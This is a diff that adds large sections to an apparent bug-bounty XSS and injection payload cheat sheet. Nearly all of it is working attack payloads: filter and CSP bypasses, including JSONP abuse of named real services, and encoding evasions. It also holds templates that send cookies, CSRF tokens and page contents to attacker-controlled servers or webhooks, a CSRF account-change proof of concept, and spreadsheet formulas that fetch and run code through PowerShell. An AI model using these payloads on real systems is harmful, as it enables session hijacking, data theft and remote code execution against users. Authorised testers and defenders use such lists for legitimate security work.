@@ -63,6 +63,404 @@ fetch('https://YOUR_SERVER/?c='+document.cookie)
 new Image().src='https://YOUR_SERVER/?t='+document.querySelector('[name=csrf]').value
 ```
 
+### Modern Browser Auto-Fire Triggers
+No user interaction needed — these execute on render. Use when `<script>` is
+filtered or the sink is HTML body / attribute context.
+
+```html
+<input autofocus onfocus=alert(1)>
+<select autofocus onfocus=alert(1)>
+<textarea autofocus onfocus=alert(1)>
+<keygen autofocus onfocus=alert(1)>
+<details open ontoggle=alert(1)>
+<details open onbeforetoggle=alert(1)>
+<button popovertarget=x>x</button><div popover id=x onbeforetoggle=alert(1)>
+<html onbeforematch=alert(1)><div hidden=until-found id=x></div>
+<input type=search value=x onsearch=alert(1) autofocus>
+<body onpageshow=alert(1)>
+<body onresize=alert(1)>
+<body onorientationchange=alert(1)>
+<marquee onstart=alert(1)>x</marquee>
+<marquee width=10 loop=2 behavior=alternate onbounce=alert(1)>
+<marquee loop=1 width=0 onfinish=alert(1)>
+<video><source onerror=alert(1)>
+<video controls onloadeddata=alert(1)><source src=x>
+<video controls onloadedmetadata=alert(1)><source src=x>
+<audio src=x onerror=alert(1)>
+<audio autoplay onplaying=alert(1)><source src=x>
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+<svg><animateTransform onbegin=alert(1) attributeName=transform dur=1s>
+<svg><set onbegin=alert(1) attributeName=x to=y dur=1s>
+<svg><animateMotion onbegin=alert(1) dur=1s>
+<svg><feImage onload=alert(1) href=data:,>
+<style>@keyframes x{}</style><div onanimationstart=alert(1) style=animation:x\ 1s>
+<div onanimationend=alert(1) style=animation:spin\ 1s>
+<div ontransitionend=alert(1) style=transition:all\ 1s>
+```
+
+### Framework-Specific Sinks (React / Angular / Vue / jQuery / Bootstrap)
+Test client-rendered apps for these constructs — they short-circuit framework
+sanitization. The user-controlled value goes straight into the sink.
+
+```jsx
+// React — dangerouslySetInnerHTML, ref callbacks, JSX URL attribute
+<div dangerouslySetInnerHTML={{__html: userInput}} />
+<img src={`javascript:alert(1)`} />
+<div ref={(el)=>el && eval(userInput)} />
+<iframe src={`data:text/html,<script>alert(1)</script>`} />
+<div style={{backgroundImage: `url(javascript:alert(1))`}} />
+React.createElement('img',{src:'x',onError:()=>alert(1)})
+```
+```html
+<!-- Angular — [innerHTML], DomSanitizer.bypassSecurityTrust*, *ngFor render -->
+<div [innerHTML]="userInput"></div>
+<iframe [src]="sanitizer.bypassSecurityTrustResourceUrl('javascript:alert(1)')"></iframe>
+<div *ngFor="let i of items" [innerHTML]="i.content"></div>
+<template [innerHTML]="trustHtml('<script>alert(1)</script>')"></template>
+<div [routerLink]="['/p', userInput]" (click)="eval(userInput)">x</div>
+
+<!-- Vue — v-html, :is dynamic component, :src/:style binding -->
+<div v-html="userInput"></div>
+<component :is="userInput"></component>
+<img :src="'javascript:alert(1)'" />
+<div :style="{backgroundImage:'url(javascript:alert(1))'}"></div>
+<iframe :src="$sanitize('<script>alert(1)</script>')"></iframe>
+```
+```javascript
+// jQuery — .html / .append / .attr / $.globalEval / .load
+$('#t').html(userInput)
+$('#t').append('<img src=x onerror=alert(1)>')
+$(userInput).appendTo('body')
+$('#t').attr('onclick','alert(1)')
+$.globalEval(userInput)
+$('#t').load('data:text/html,<script>alert(1)</script>')
+```
+```html
+<!-- Bootstrap — data-bs-html=true on tooltip / popover renders raw HTML -->
+<div data-bs-toggle="tooltip" data-bs-html="true" title="<img src=x onerror=alert(1)>">
+<div data-bs-toggle="popover" data-bs-html="true" data-bs-content="<script>alert(1)</script>">
+```
+
+### JSONP Callback Abuse via Trusted CDNs (CSP whitelist bypass)
+When CSP allows `*.google.com`, `*.facebook.com`, `*.twitter.com`, etc., point
+`<script src>` at any JSONP endpoint on that origin and pass `alert(1)` as the
+`callback` / `jsonp` parameter — the response wraps your JS in a real script
+that loads from the trusted origin.
+
+```html
+<script src="https://www.google.com/complete/search?client=chrome&jsonp=alert(1);"></script>
+<script src="https://accounts.google.com/o/oauth2/revoke?callback=alert(1);"></script>
+<script src="https://maps.googleapis.com/maps/api/js?callback=alert"></script>
+<script src="https://suggestqueries.google.com/complete/search?client=youtube&jsonp=alert(1);"></script>
+<script src="https://api.twitter.com/1/statuses/oembed.json?callback=alert(1);"></script>
+<script src="https://cdn.syndication.twimg.com/widgets/timelines?callback=alert(1);"></script>
+<script src="https://www.youtube.com/oembed?callback=alert(1);"></script>
+<script src="https://api.github.com/repos/user/repo?callback=alert(1);"></script>
+<script src="https://connect.facebook.net/en_US/sdk.js#xfbml=1&appId=123&callback=alert(1);"></script>
+<script src="https://graph.facebook.com/me?callback=alert"></script>
+<script src="https://vimeo.com/api/oembed.json?callback=alert(1);"></script>
+<script src="https://api.flickr.com/services/rest?format=json&jsoncallback=alert(1);"></script>
+<script src="https://api.imgur.com/3/gallery/hot?callback=alert"></script>
+<script src="https://api.reddit.com/r/all/hot.json?jsonp=alert"></script>
+<script src="https://api.tumblr.com/v2/blog/x.tumblr.com/info?callback=alert"></script>
+<script src="https://api.soundcloud.com/resolve?url=http://soundcloud.com/x&callback=alert"></script>
+<script src="https://api.twitch.tv/kraken/users/x?callback=alert"></script>
+```
+
+### `alert` / `(`/`'` Blocked → Function-Constructor and Indirect-Call Variants
+```javascript
+// alert blocked → reach it through prototype/constructor chains
+[]['constructor']['constructor']('alert(1)')()
+({}).constructor.constructor('alert(1)')()
+(()=>{}).constructor('alert(1)')()
+(async()=>{}).constructor('alert(1)')()
+(function*(){}).constructor('alert(1)')()
+new Function('alert(1)')()
+Reflect.construct(Function,['alert(1)'])()
+Reflect.apply(eval,window,['alert(1)'])
+
+// alert blocked, "alert" string blocked → assemble at runtime
+window['ale'+'rt'](1)
+self[`al`+`ert`](1)
+globalThis['ale'+'rt'](1)
+top[/al/.source+/ert/.source](1)
+top[8680439..toString(30)](1)              // base-30 string trick
+window[atob('YWxlcnQ=')](1)
+window[String.fromCharCode(97,108,101,114,116)](1)
+Object.getPrototypeOf(window).alert.call(this,1)
+Reflect.get(window,'alert')(1)
+
+// Parens blocked → tagged template literals
+alert`1`
+setTimeout`alert\x281\x29`
+new Function`return alert``1`
+throw new Error`alert\x281\x29`           // window.onerror sink
+location.replace`javascript:alert\x281\x29`
+
+// Quotes blocked
+alert(/XSS/.source)
+alert(String.fromCharCode(49))
+alert(parseInt(1))
+```
+
+### Encoding & Unicode Filter Bypass
+```html
+<!-- HTML entity (decimal / hex) inside attribute or comment -->
+<img src=x onerror=alert&#40;1&#41;>
+<img src=x onerror="&#x61;&#x6C;&#x65;&#x72;&#x74;&#x28;&#x31;&#x29;">
+&#60;script&#62;alert(1)&#60;/script&#62;
+
+<!-- Double URL encode (server decodes once, browser decodes again) -->
+%253Cscript%253Ealert(1)%253C/script%253E
+
+<!-- Octal HTML escape -->
+\74script\76alert(1)\74/script\76
+
+<!-- JS Unicode escapes inside identifier (parses as alert) -->
+<script>alert(1)</script>
+<script>\u{61}\u{6c}\u{65}\u{72}\u{74}(1)</script>
+<img src=x onload=alert(1)>
+<svg onload=alert(1)>
+
+<!-- Mixed string escape -->
+<script>eval('alert(1)')</script>
+<script>eval('al\x65rt(1)')</script>
+<script>eval('ale\162t(1)')</script>
+<script>eval(unescape('%u0061%u006C%u0065%u0072%u0074%u0028%u0031%u0029'))</script>
+
+<!-- Homoglyph / fullwidth (filter is ASCII-only) -->
+<ｓｃｒｉｐｔ>alert(1)</ｓｃｒｉｐｔ>
+<script>аlert(1)</script>            <!-- Cyrillic 'а' -->
+<ſcript>alert(1)</ſcript>            <!-- Latin long-S -->
+<script>αlert(1)</script>            <!-- Greek alpha -->
+
+<!-- Bidi / zero-width injection -->
+<scr‌ipt>alert(1)</scr‌ipt>           <!-- ZWNJ inside identifier -->
+<script>alert(1/*‮⁦x⁩‭*/)</script>    <!-- RLO/LRI/PDI -->
+
+<!-- Whitespace inside tag (parsers differ on accepted separators) -->
+<script\x09src=data:,alert(1)></script>
+<script\x0Asrc=data:,alert(1)></script>
+<script\x0Csrc=data:,alert(1)></script>
+<img\x20src=x\x20onerror=alert(1)>
+<img/src=x/onerror=alert(1)>
+<img&#32;src=x&#32;onerror=alert(1)>
+<img\fsrc=x\fonerror=alert(1)>
+```
+
+### Tag-Confusion / Parser-Differential
+Filter strips one occurrence of `<script>`, or HTML parser absorbs malformed
+input differently than the regex.
+
+```html
+<scr<script>ipt>alert(1)</script>
+<<script>alert(1)</script>
+<script<>alert(1)</script>
+<svg><script>alert&#40;1&#41;</script></svg>
+
+<!-- noscript / xmp / noframes / noembed parsing escape -->
+<noscript><p title="</noscript><img src=x onerror=alert(1)>"></p>
+<noembed><p title="</noembed><img src=x onerror=alert(1)>"></p>
+<noframes><p title="</noframes><img src=x onerror=alert(1)>"></p>
+<xmp><script>alert(1)</script></xmp>
+<plaintext><script>alert(1)</script>
+<listing><script>alert(1)</script></listing>
+
+<!-- Math / SVG foreign-content lift (HTML5 parser quirk) -->
+<math><mtext><option><FAKE><option><mglyph><svg><mtext><textarea><path id=*/alert(1)/*>
+<math><mi xlink:href="javascript:alert(1)">XSS</mi>
+<math><mi//xlink:href="data:x,<script>alert(1)</script>">
+<svg><foreignObject><script>alert(1)</script></foreignObject></svg>
+<svg><use href="#x"/></svg><defs><g id="x"><script>alert(1)</script></g></defs>
+<svg><a xlink:href="javascript:alert(1)"><text>XSS</text></a></svg>
+
+<!-- Form / table re-parenting bug -->
+<form><math><mtext></form><form><mglyph><style></math><img src onerror=alert(1)>
+<svg></p><style><g title="</style><img src=x onerror=alert(1)>">
+
+<!-- Nested closing tags break naive regex -->
+</script><svg/onload=alert(1)>
+</title><script>alert(1)</script>
+</style><script>alert(1)</script>
+</textarea><script>alert(1)</script>
+```
+
+### CSP Nonce / Base-Tag / `srcdoc` Bypass
+```html
+<!-- Empty / null / commented nonce often valid in misconfigured CSP -->
+<script nonce="">alert(1)</script>
+<script nonce="null">alert(1)</script>
+<script nonce="undefined">alert(1)</script>
+<script nonce="<!-- comment -->">alert(1)</script>
+
+<!-- Base-tag CSP bypass — overrides relative <script src> -->
+<base href="data:"><script nonce="VALID_NONCE_FROM_PAGE" src="text/javascript,alert(1)"></script>
+<base href="//evil.com/"><script src="evil.js"></script>
+
+<!-- iframe srcdoc — child frame inherits SOP, runs script even if parent CSP blocks inline -->
+<iframe srcdoc="<script>parent.alert(1)</script>">
+<iframe srcdoc="&lt;script&gt;parent.alert(1)&lt;/script&gt;">
+
+<!-- Dynamic ESM import -->
+<script>import('data:text/javascript,alert(1)')</script>
+<script>import(URL.createObjectURL(new Blob(['alert(1)'],{type:'text/javascript'})))</script>
+
+<!-- ServiceWorker / SharedWorker / Worker code execution -->
+<script>new Worker(URL.createObjectURL(new Blob(['alert(1)'],{type:'text/javascript'})))</script>
+<script>navigator.serviceWorker.register('data:text/javascript,fetch(`//pwned.attacker.com`)')</script>
+```
+
+### postMessage Listener → Sink Chains (DOM XSS escalation)
+```javascript
+// Listener that eval()s message body
+window.addEventListener('message', e => Function(e.data)());
+postMessage('alert(1)', '*');
+
+// Listener that redirects to message
+window.addEventListener('message', e => location = e.data);
+postMessage('javascript:alert(1)', '*');
+
+// document.write of message body
+window.onmessage = e => document.write(e.data);
+postMessage('<img src=x onerror=alert(1)>', '*');
+
+// BroadcastChannel cross-tab
+new BroadcastChannel('xss').postMessage('alert(1)');
+new BroadcastChannel('xss').onmessage = e => eval(e.data);
+```
+
+### Mutation / Animation / Observer Auto-Fire (silent execution)
+```html
+<style>@keyframes x{}</style>
+<div onanimationstart=alert(1) style=animation:x\ 1s>
+<div onanimationend=alert(1) style=animation:spin\ 1s>
+<div ontransitionend=alert(1) style=transition:all\ 1s onmouseover=this.style.color='red'>
+<script>new MutationObserver(()=>alert(1)).observe(document,{childList:true,subtree:true})</script>
+<script>new ResizeObserver(()=>alert(1)).observe(document.body)</script>
+<script>new IntersectionObserver(()=>alert(1)).observe(document.body)</script>
+<script>new PerformanceObserver(()=>alert(1)).observe({entryTypes:['navigation']})</script>
+```
+
+### Mobile Touch / Pointer / Gesture Triggers
+```html
+<div ontouchstart=alert(1)>x</div>
+<div ontouchend=alert(1)>x</div>
+<div ontouchmove=alert(1)>x</div>
+<div onpointerdown=alert(1)>x</div>
+<div onpointerup=alert(1)>x</div>
+<div ongesturestart=alert(1)>x</div>
+<div ongesturechange=alert(1)>x</div>
+<body ondevicemotion=alert(1)>
+<body ondeviceorientation=alert(1)>
+```
+
+### Shadow DOM / Template / Web Components
+```html
+<!-- Declarative shadow DOM with slotchange -->
+<template shadowrootmode=open><slot onslotchange=alert(1)>
+
+<!-- Template content not parsed until cloned -->
+<template><script>alert(1)</script></template>
+
+<!-- Closed shadow root hides payload from DOM scanners -->
+<div id=x><script>document.getElementById('x').attachShadow({mode:'closed'}).innerHTML='<img src=x onerror=alert(1)>'</script></div>
+
+<!-- Dialog (less filtered than script/img) -->
+<dialog open onclose="fetch('https://YOUR_SERVER/?c='+document.cookie)">x</dialog>
+```
+
+### Cookie / Token / DOM Exfil Templates (replace alert in real PoC)
+```javascript
+// Cookie / CSRF token exfil
+fetch('https://YOUR_SERVER/?c='+document.cookie)
+new Image().src='https://YOUR_SERVER/?c='+document.cookie
+navigator.sendBeacon('https://YOUR_SERVER/log', document.body.innerHTML)
+fetch('https://YOUR_SERVER/?t='+document.querySelector('meta[name=csrf-token]').content)
+
+// DNS exfil — works when outbound HTTP is firewalled
+fetch(`//${btoa(document.cookie)}.YOUR_SERVER`)
+new Image().src=`//${location.hostname.replace(/\./g,'-')}.YOUR_SERVER`
+
+// State-changing PoC — read CSRF token, then submit POST in victim session
+fetch('/account/email').then(r=>r.text()).then(html=>{
+  const t = html.match(/name="csrf"[^>]*value="([^"]+)"/)[1];
+  fetch('/account/email',{method:'POST',body:new URLSearchParams({csrf:t,email:'attacker@x'})});
+});
+
+// Storage / IDB scrape
+JSON.stringify(localStorage)
+JSON.stringify(sessionStorage)
+
+// Service-worker persistence (survives navigation)
+navigator.serviceWorker.register('data:text/javascript,addEventListener("fetch",e=>e.respondWith(new Response("pwn")))')
+```
+
+### Webhook-Backed Universal Reporter Polyglot
+Drops into almost any context (script/title/style/textarea/iframe/noscript) and
+exfils host + path + cookie to your webhook.
+
+```html
+//*'/*\'/*"/*\"/*`/*\`--></Title/</Style/</Script/</textArea/</iFrame/</noScript>
+<script>
+l=window.location;d=document;
+new Image().src='https://YOUR_WEBHOOK/?h='+l.host+'&p='+l.pathname+'&s='+l.search+'&c='+d.cookie;
+</script>
+```
+
+XHR variant (POST, larger payload, includes UUID for de-dup):
+
+```html
+//*'/*\'/*"/*\"/*`/*\`--></Title/</Style/</Script/</textArea/</iFrame/</noScript>
+<script>var x=new XMLHttpRequest();l=window.location;
+x.open('POST','https://YOUR_WEBHOOK');
+x.setRequestHeader('Content-type','application/x-www-form-urlencoded');
+x.send('i=UUID&h='+l.host+'&p='+l.pathname+'&s='+l.search+'&c='+document.cookie);
+</script>
+```
+
+### JJEncode / Alphabet-Free (filter blocks alphanumerics or keywords)
+```javascript
+// JSFuck — only []()!+ characters, builds any string from coercion primitives
+[]["constructor"]["constructor"]("alert(1)")()
+""["constructor"]["constructor"]("alert(1)")()
+
+// Non-ASCII identifier alphabet — JS allows Unicode identifiers, so build alert
+// out of CJK / Arabic / Cuneiform variable names. Useful when filter blocks
+// only ASCII letters or specific keywords.
+ا='',ب=!ا+ا,ت=!ب+ا,ث=ا+{},ج=ب[ا++],ح=ب[خ=ا],د=++خ+ا,ذ=ث[خ+د],
+ب[ذ+=ث[ا]+(ب.ت+ث)[ا]+ت[د]+ج+ح+ب[خ]+ذ+ج+ث[ا]+ح][ذ](ت[ا]+ت[خ]+ب[د]+ح+ج+"(1)")()
+
+甲='',乙=!甲+甲,丙=!乙+甲,丁=甲+{},戊=乙[甲++],己=乙[庚=甲],辛=++庚+甲,壬=丁[庚+辛],
+乙[壬+=丁[甲]+(乙.丙+丁)[甲]+丙[辛]+戊+己+乙[庚]+壬+戊+丁[甲]+己][壬](丙[甲]+丙[庚]+乙[辛]+己+戊+"(1)")()
+```
+
+### `javascript:` URL Variants (link / form / iframe sinks)
+```
+javascript:alert(1)
+JaVaScRiPt:alert(1)
+java&#x09;script:alert(1)
+java&#x0A;script:alert(1)
+java&#x0D;script:alert(1)
+&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;
+JavaScript://%250Aalert(1)//
+javascript:`${alert(1)}`
+data:text/html,<script>alert(1)</script>
+data:text/javascript,alert(1)
+vbscript:alert(1)
+```
+
+### CSV / Spreadsheet Formula Injection (XSS-adjacent)
+Stored input rendered into Excel / Sheets / LibreOffice → DDE / hyperlink
+exec on open. Submit as report when the export is delivered to internal staff.
+
+```
+=cmd|'/C calc'!A1
+=HYPERLINK("http://evil.com","Click me")
+@SUM(1+1)*cmd|'/C calc'!A1
+=2+3+cmd|'/C powershell IEX(wget 0r.pe/p -UseBasicParsing)'!A1
++1-1+cmd|'/C calc'!A1
+```
+
 ## SSRF Payloads
 
 ### Internal Targets
@@ -479,7 +877,62 @@ document.getElementById('x').attachShadow({mode:'closed'}).innerHTML=
 
 <!-- Comment injection bypass -->
 e/**/v/**/a/**/l(document./**/cookie)
+
+<!-- Generic context-breaker pre-payloads (common in disclosed-report PoCs) -->
+6'%22()%26%25%22%3E%3Csvg/onload=prompt(1)%3E/
+;window/*aabb*/['al'%2b'ert'](document./*aabb*/Location);
+"><A%20%252F=""Href=%20JavaScript:k=%27a%27,top[k%2B%27lert%27](origin)>
+<dETAILS%0aopen%0aonToGgle%0a%3d%0aa%3dprompt,a(origin)%20x>
+`'";//><img/src=x onError="${x};alert(`1`);">
+`'";//><Img Src=a OnError=location=src>
+`'";//></h1><Svg+Only%3d1+OnLoad%3dconfirm(atob("WW91IGhhdmUgYmVlbiBoYWNrZWQgYnkgb3R0ZXJseSE%3d"))>
+
+<!-- "alert" string blocked, base-30 numeric encode -->
+<img src=x onerror=top[8680439..toString(30)](1)>
+
+<!-- Constructor-chain reach when "alert" string filtered -->
+<svg onload="new Function`["Y000!"].find(alert)`">
+<img/src=x/onerror=this[location.hash.slice(1)](1)>
+
+<!-- Bypass when on*= attributes are filtered, but javascript: URL is allowed -->
+<form><isindex formaction="javascript&colon;confirm(1)">
+<svg><style>{font-family&colon;'<iframe/onload=confirm(1)>'
+
+<!-- Quote-mark differential — backtick-only execution -->
+<img src ?itworksonchrome?\/onerror = alert(1)
+<script itworksinallbrowsers>/*<script* */alert(1)</script
 ```
+
+## XSS Stored — Underhunted Surfaces
+
+Stored XSS pays more than reflected. These render contexts are commonly missed
+by automated scanners and overlooked by hunters:
+
+```
+filenames                    — uploaded file's name reflected in download/list view
+EXIF metadata                — image Title/Author/Comment/UserComment fields
+SVG metadata                 — <title>, <desc>, <metadata> inside an SVG upload
+PDF metadata                 — Title, Author, Subject, Keywords (via exiftool/pdftk)
+Office docs                  — DOCX core.xml dc:creator/dc:title
+support tickets              — admin/agent dashboard renders user-submitted text
+audit logs / event history   — admin views often render raw input as "what user did"
+notification emails          — server renders user input into outbound HTML
+push notifications           — title/body shown by OS, sometimes by web app preview
+display name / username      — header bar, mention autocomplete, @-suggestion list
+profile bio / company name   — appears on cards, hover popovers, mention previews
+billing fields               — invoice/receipt PDF + admin order detail page
+group/team/org names         — sidebar, breadcrumbs, breadcrumb tooltip
+markdown previews            — `![x](javascript:alert(1))`, `<img src=x onerror=...>` if HTML allowed
+chat/comment quote-replies   — embedded "quoting" of prior message renders raw
+file-version comments        — many SaaS products render plaintext as HTML on hover
+admin-impersonation views    — superuser "view as user" pages re-render user data
+mobile push deep-link params — saved param later opens in WebView with HTML render
+```
+
+For each surface above: submit a benign canary first, then locate every place
+that canary appears (list view, detail view, admin panel, email, notification,
+PDF, mobile deep link). Privileged-viewer renders (admin / support / auditor)
+convert low-risk stored XSS into high severity.
 
 ## DOM XSS Sources and Sinks
 
